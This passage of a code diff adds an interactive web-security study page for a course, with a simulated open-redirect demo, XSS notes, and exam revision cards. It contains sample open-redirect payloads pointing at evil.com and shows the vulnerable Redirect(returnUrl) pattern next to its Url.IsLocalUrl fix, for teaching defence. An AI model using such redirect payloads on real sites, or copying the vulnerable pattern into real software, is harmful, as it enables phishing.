+        '<tr><td>DOM-based</td><td>Read by client JS (location.hash) into <code>innerHTML</code></td><td>The victim\'s browser — no server echo</td><td>Use <code>textContent</code>; avoid <code>innerHTML</code></td></tr>' +
+      '</table></div>' +
+      '<pre class="code">' + esc([
+        "<!-- Razor view: safe by default -->",
+        "<p>@Model.Comment</p>          <!-- encodes <script> into &lt;script&gt; -->",
+        "",
+        "<!-- dangerous: bypasses encoding -->",
+        "<p>@Html.Raw(Model.Comment)</p>  <!-- the browser runs the script -->"
+      ].join("\n")) + '</pre>';
+
+    var REDIR_HTML =
+      '<dl class="kv">' +
+        '<dt>Boundary</dt><dd>User text → <b>the browser\'s next destination</b> (the Location header)</dd>' +
+        '<dt>Payload</dt><dd><code>returnUrl=https://evil.com/phish</code> — a link that starts on the real site, e.g. the login page</dd>' +
+        '<dt>What it becomes</dt><dd><code>302 Location: https://evil.com/phish</code> — the real site sends the visitor to the attacker</dd>' +
+        '<dt>The fix</dt><dd><code>Url.IsLocalUrl(returnUrl)</code> before redirecting (or <code>LocalRedirect(returnUrl)</code>, or an allowlist)</dd>' +
+      '</dl>' +
+      '<div class="seg" id="rdef" style="margin-top:12px">' +
+        '<button data-rd="vuln" aria-pressed="true">Vulnerable: Redirect(returnUrl)</button>' +
+        '<button data-rd="safe" aria-pressed="false">Fixed: Url.IsLocalUrl(returnUrl)</button>' +
+      '</div>' +
+      '<div class="field" style="margin-top:9px"><label>returnUrl from the link after login</label><input id="rin" type="text" spellcheck="false" value="https://evil.com/phish" /></div>' +
+      '<div class="presets" id="rpresets">' +
+        '<button class="ghost" data-rp="https://evil.com/phish">https://evil.com/phish</button>' +
+        '<button class="ghost" data-rp="//evil.com/phish">//evil.com/phish</button>' +
+        '<button class="ghost" data-rp="https://mybank.com.evil.com">mybank.com.evil.com</button>' +
+        '<button class="ghost" data-rp="/orders">/orders (local)</button>' +
+        '<button class="ghost" data-rp="https://mybank.com/orders">https://mybank.com/orders</button>' +
+      '</div>' +
+      '<div class="vctl" style="margin:10px 0 0"><button class="go" id="rgo">Sign in →</button></div>' +
+      '<div class="browser">' +
+        '<div class="bbar"><span class="bdots"><i></i><i></i><i></i></span><span class="urlbar" id="rurl"></span></div>' +
+        '<div class="bbody" id="rbody"></div>' +
+      '</div>' +
+      '<pre class="code">' + esc([
+        "// login action — after checking the password",
+        "if (Url.IsLocalUrl(returnUrl))",
+        "    return Redirect(returnUrl);        // only local paths (or same host) allowed",
+        "return RedirectToAction(\"Index\", \"Home\");",
+        "",
+        "// or: LocalRedirect(returnUrl) throws InvalidOperationException if it is not local"
+      ].join("\n")) + '</pre>';
+
+    body.innerHTML =
+      '<div class="vcard">' +
+        '<div class="seg" id="wdoors">' +
+          '<button data-w="sql" aria-pressed="true">SQL</button>' +
+          '<button data-w="html" aria-pressed="false">HTML / JavaScript</button>' +
+          '<button data-w="redir" aria-pressed="false">Redirect</button>' +
+        '</div>' +
+        '<div id="wcontent"></div>' +
+      '</div>';
+
+    var doorsEl = body.querySelector("#wdoors"), contentEl = body.querySelector("#wcontent");
+    function isLocal(v) {
+      v = (v || "").trim();
+      if (v === "") return true;
+      if (/^(https?:)?\/\/mybank\.com(?=[\/?#]|$)/i.test(v)) return true;
+      if (/^[a-z][a-z0-9+.\-]*:/i.test(v) || v.slice(0, 2) === "//") return false;
+      if (v.slice(0, 2) === "/\\" || v.slice(0, 2) === "\\\\") return false;
+      return v.charAt(0) === "/";
+    }
+    function localDest(v) {
+      if (/^https?:/i.test(v)) return v;
+      if (v.slice(0, 2) === "//") return "https:" + v;
+      return "https://mybank.com" + (v.charAt(0) === "/" ? v : "/" + v);
+    }
+    function mountRedir() {
+      var def = "vuln", seq = 0;
+      var input = contentEl.querySelector("#rin"), url = contentEl.querySelector("#rurl"), rb = contentEl.querySelector("#rbody"), go = contentEl.querySelector("#rgo");
+      var defEl = contentEl.querySelector("#rdef");
+      function idle() {
+        seq++;
+        var v = input.value;
+        url.className = "urlbar";
+        url.textContent = "https://mybank.com/login?returnUrl=" + encodeURIComponent(v);
+        rb.innerHTML = "<b>Login page on mybank.com.</b> The link carried <code>returnUrl</code>. Press <b>Sign in</b> to see where the server sends the browser next.";
+      }
+      defEl.addEventListener("click", function (e) {
+        var b = e.target.closest("[data-rd]"); if (!b) return;
+        def = b.dataset.rd; press(defEl, "data-rd", def); idle();
+      });
+      contentEl.querySelector("#rpresets").addEventListener("click", function (e) {
+        var b = e.target.closest("[data-rp]"); if (!b) return;
+        input.value = b.dataset.rp; idle();
+      });
+      input.addEventListener("input", idle);
+      go.addEventListener("click", function () {
+        var v = input.value.trim();
+        var local = isLocal(v);
+        var mySeq = ++seq;
+        rb.innerHTML = "<b>Checking the password…</b> then the app builds the redirect from <code>returnUrl</code>.";
+        later(function () {
+          if (mySeq !== seq) return;
+          var dest, bad = false;
+          if (def === "vuln") { dest = local ? localDest(v) : v; bad = !local; }
+          else { dest = local ? localDest(v) : "https://mybank.com/"; bad = false; }
+          url.textContent = dest;
+          url.className = "urlbar " + (bad ? "bad" : "good");
+          if (bad) {
+            rb.innerHTML = "<b>" + esc(dest) + " — you left mybank.com.</b> The server sent <code>Location: " + esc(dest) + "</code>. The victim clicked a genuine mybank.com link and watched the login succeed, so the phishing page that appears next looks completely trustworthy. <b>That is open redirect.</b>";
+          } else if (!local) {
+            rb.innerHTML = "<b>Stopped — safely sent home.</b> <code>Url.IsLocalUrl(returnUrl)</code> returned <b>false</b> for <code>" + esc(v) + "</code>, so the app ignored it and redirected to <code>/</code>. The attacker's link only lands on the normal home page.";
+          } else {
+            rb.innerHTML = "<b>Landed on " + esc(dest) + ".</b> A local path passes the check — this is the only kind of returnUrl the app should follow without an allowlist.";
+          }
+        }, 450);
+      });
+      idle();
+    }
+    function draw() {
+      press(doorsEl, "data-w", door);
+      if (door === "sql") { contentEl.innerHTML = SQL_HTML; }
+      else if (door === "html") { contentEl.innerHTML = HTML_HTML; }
+      else { contentEl.innerHTML = REDIR_HTML; mountRedir(); }
+    }
+    doorsEl.addEventListener("click", function (e) {
+      var b = e.target.closest("[data-w]"); if (!b) return;
+      door = b.dataset.w; draw();
+    });
+    draw();
+  }
+},
+
+/* ---------------- 9 · unit gates ---------------- */
+{
+  id: "gates", nav: "9 unit gates", u: "all", plain: true,
+  tag: "CSC378 · all 9 units", title: "The 9 unit gates — answer each question out loud",
+  hook: "Each unit in <code>data/sure.js</code> has a <b>hook</b>, one <b>gate question</b>, the big <b>idea</b> and a <b>one-liner</b>. If you can answer the gate question cold, you can start almost any question from that unit — mark order is shown so you know where the marks live.",
+  build: function (body) {
+    var S = window.SURE && window.SURE.subjects && window.SURE.subjects.ncc;
+    if (!S) { body.innerHTML = '<div class="vcard"><p class="vnote">Unit data not found — keep <code>data/sure.js</code> next to this page.</p></div>'; return; }
+    var units = S.units.slice();
+    var byMarks = false;
+    body.innerHTML = '<div class="vctl"><button class="ghost" id="gsort" aria-pressed="false">Sort: paper order (U1 → U9)</button><span class="vstep" id="gsum"></span></div><div class="gates" id="ggrid"></div>';
+    function draw() {
+      var arr = units.slice();
+      if (byMarks) arr.sort(function (a, b) { return b.m - a.m || a.n - b.n; }); else arr.sort(function (a, b) { return a.n - b.n; });
+      var sortBtn = body.querySelector("#gsort");
+      sortBtn.setAttribute("aria-pressed", String(byMarks));
+      sortBtn.textContent = byMarks ? "Sort: by marks (high → low)" : "Sort: paper order (U1 → U9)";
+      body.querySelector("#gsum").textContent = S.totalQ + " questions · " + S.totalM + " marks";
+      body.querySelector("#ggrid").innerHTML = arr.map(function (u) {
+        var top = u.top || {};
+        return '<div class="gate">' +
+          '<div class="ghead"><span class="gnum">U' + u.n + '</span><span class="gname">' + esc(u.name) + '</span><span class="gmarks">' + u.m + ' marks · ' + u.share + '%</span></div>' +
+          '<p class="ghook"><b>Hook:</b> ' + esc(u.hook || "") + '</p>' +
+          '<p class="gq">' + esc((u.gate && u.gate.q) || "") + '</p>' +
+          '<p class="ghook" style="margin-bottom:0">' + u.q + ' questions · ' + u.m + ' marks · top: ' + esc(top.id || "—") + ' (' + esc(top.marks || "?") + 'm)</p>' +
+          '<div class="vctl" style="margin:9px 0 0"><button class="ghost gbtn">Reveal answer ↓</button></div>' +
+          '<div class="ga">' +
+            '<p><b>Answer:</b> ' + esc((u.gate && u.gate.a) || "") + '</p>' +
+            '<p><b>The idea:</b> ' + esc(u.idea || "") + '</p>' +
+            '<p><b>One line:</b> ' + esc(u.one || "") + '</p>' +
+          '</div>' +
+        '</div>';
+      }).join("");
+    }
+    body.querySelector("#gsort").addEventListener("click", function () { byMarks = !byMarks; draw(); });
+    body.querySelector("#ggrid").addEventListener("click", function (e) {
+      var b = e.target.closest(".gbtn"); if (!b) return;
+      var card = b.closest(".gate");
+      var openNow = card.classList.toggle("open");
+      b.textContent = openNow ? "Hide answer ↑" : "Reveal answer ↓";
+    });
+    draw();
+  }
+}
+
+];
+
+/* =========================================================
+   chrome
+   ========================================================= */
+function render(id) {
+  clearT();
+  var t = TOPICS.filter(function (x) { return x.id === id; })[0] || TOPICS[0];
+  Array.prototype.forEach.call(tabsEl.querySelectorAll("button"), function (b) {
+    b.setAttribute("aria-pressed", String(b.dataset.id === t.id));
+  });
+  var html = '<div class="vizhead"><span class="vtag">' + esc(t.tag) + '</span><h2>' + esc(t.title) + '</h2></div>' +
+    '<div class="hookbox"><b>The surprising bit</b><p>' + t.hook + '</p></div>' +
+    '<div id="deepbody"></div>';
+  if (!t.plain) {
+    html += '<div class="vcard logiccard"><h3 class="vh3">The logic, in plain words</h3>' + t.logic + '</div>' +
+      '<div class="mythbox"><div class="myth"><span>Myth</span>' + esc(t.myth.m) + '</div><div class="truth"><span>Truth</span>' + esc(t.myth.t) + '</div></div>' +
+      '<div class="writemark"><h3>Say this in the exam — the marks</h3><ol class="marks">' +
+        t.marks.map(function (m) { return '<li><b>' + esc(m[0]) + '</b><span>' + m[1] + '</span></li>'; }).join("") +
+      '</ol></div>' +
+      refsHtml(t.refs);
+  }
+  stage.innerHTML = html;
+  t.build(document.getElementById("deepbody"));
+}
+
+tabsEl.innerHTML = TOPICS.map(function (t) {
+  return '<button data-id="' + t.id + '" aria-pressed="false">' + esc(t.nav) + '<em>' + esc(t.u) + '</em></button>';
+}).join("");
+tabsEl.addEventListener("click", function (e) {
+  var b = e.target.closest("button[data-id]"); if (!b) return;
+  try { history.replaceState(null, "", "#" + b.dataset.id); } catch (err) {}
+  render(b.dataset.id);
+  window.scrollTo(0, 0);
+});
+stage.addEventListener("click", function (e) {
+  var g = e.target.closest("[data-goto]"); if (!g) return;
+  var id = g.getAttribute("data-goto");
+  try { history.replaceState(null, "", "#" + id); } catch (err) {}
+  render(id);
+  window.scrollTo(0, 0);
+});
+document.getElementById("theme").addEventListener("click", function () {
+  var n = document.documentElement.getAttribute("data-theme") === "light" ? "dark" : "light";
+  document.documentElement.setAttribute("data-theme", n);
+  try { localStorage.setItem("csit6.theme", n); } catch (e) {}
+});
+window.addEventListener("hashchange", function () {
+  var id = (location.hash || "").replace(/^#/, "");
+  if (TOPICS.some(function (x) { return x.id === id; })) render(id);
+});
+
+var initial = (location.hash || "").replace(/^#/, "");
+render(TOPICS.some(function (x) { return x.id === initial; }) ? initial : "onion");
+})();
+</script>
+</body>
+</html>
